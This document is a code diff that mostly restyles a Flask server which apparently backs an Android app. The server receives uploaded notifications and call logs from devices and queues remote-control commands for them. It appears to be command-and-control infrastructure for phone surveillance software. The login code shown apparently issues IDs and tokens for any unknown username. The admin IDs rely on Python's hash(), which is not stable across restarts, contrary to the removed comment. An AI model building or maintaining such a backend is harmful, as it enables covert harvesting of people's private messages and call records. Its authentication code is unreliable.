@@ -30,8 +30,7 @@ COMMANDS_FILE = 'commands.json'
 MEDIA_TTL_SECONDS = 10 * 60
 
 def load_json(path, default=None):
-    if not os.path.exists(path):
-        return default if default is not None else {}
+    if not os.path.exists(path): return default if default is not None else {}
     try:
         with open(path, 'r') as f: return json.load(f)
     except Exception: return default if default is not None else {}
@@ -61,8 +60,7 @@ def set_meta(admin_id, meta):
     all_meta = load_meta()
     entry = all_meta.get(admin_id, {})
     for k, v in meta.items():
-        if v != '' and v is not None and v != 'null':
-            entry[k] = v
+        if v != '' and v is not None and v != 'null': entry[k] = v
     entry["last_update"] = int(time.time())
     all_meta[admin_id] = entry
     save_meta(all_meta)
@@ -75,10 +73,7 @@ def add_notification(admin_id, app_name, title, text):
     save_notify(all_notify)
 
 def hash_password(pwd): return hashlib.sha256(pwd.encode()).hexdigest()
-def make_admin_id(username):
-    # Username se hi ek permanent ID bana rahe hain taaki restart pe na badle
-    base_id = "admin_" + str(abs(hash(username)))[:10]
-    return base_id
+def make_admin_id(username): return "admin_" + str(abs(hash(username)))[:10]
 
 def get_admin_dir(admin_id, media_type):
     path = os.path.join(BASE_DIR, admin_id, media_type)
@@ -132,7 +127,6 @@ def api_login():
     accounts = load_accounts()
     acc = accounts.get(uname)
     
-    # AGAR ACCOUNT FILE DELETE HO GAYI (Render restart), TOH USERNAME SE PERMANENT ID BANAO
     if not acc:
         admin_id = make_admin_id(uname)
         token = secrets.token_hex(24)
@@ -162,7 +156,6 @@ def api_meta(admin_id):
     if admin_id != request.admin_id: return jsonify({})
     return jsonify(load_meta().get(admin_id, {}))
 
-# --- NOTIFICATIONS ROUTES ---
 @app.route('/api/notifications/<admin_id>', methods=['GET'])
 @login_required
 def api_notifications(admin_id):
@@ -183,7 +176,6 @@ def delete_notification():
     data = request.get_json() or {}
     idx = data.get('index')
     if idx is None: return jsonify({"status": "error"}), 400
-    
     all_notify = load_notify()
     admin_notifs = all_notify.get(request.admin_id, [])
     if 0 <= idx < len(admin_notifs):
@@ -193,7 +185,6 @@ def delete_notification():
         return jsonify({"status": "ok"})
     return jsonify({"status": "error"}), 400
 
-# --- CALL LOGS ROUTES ---
 @app.route('/api/call_logs/<admin_id>', methods=['GET'])
 @login_required
 def api_call_logs(admin_id):
@@ -208,7 +199,6 @@ def clear_calls():
     save_calls(all_calls)
     return jsonify({"status": "ok"})
 
-# --- REMOTE CONTROL COMMANDS ---
 @app.route('/api/send_command', methods=['POST'])
 @login_required
 def send_command():
@@ -231,7 +221,6 @@ def get_command(admin_id):
         return jsonify({"command": cmd['type']})
     return jsonify({"command": "none"})
 
-# --- APK DATA RECEIVERS ---
 @app.route('/upload_notification', methods=['POST'])
 def upload_notification():
     try:
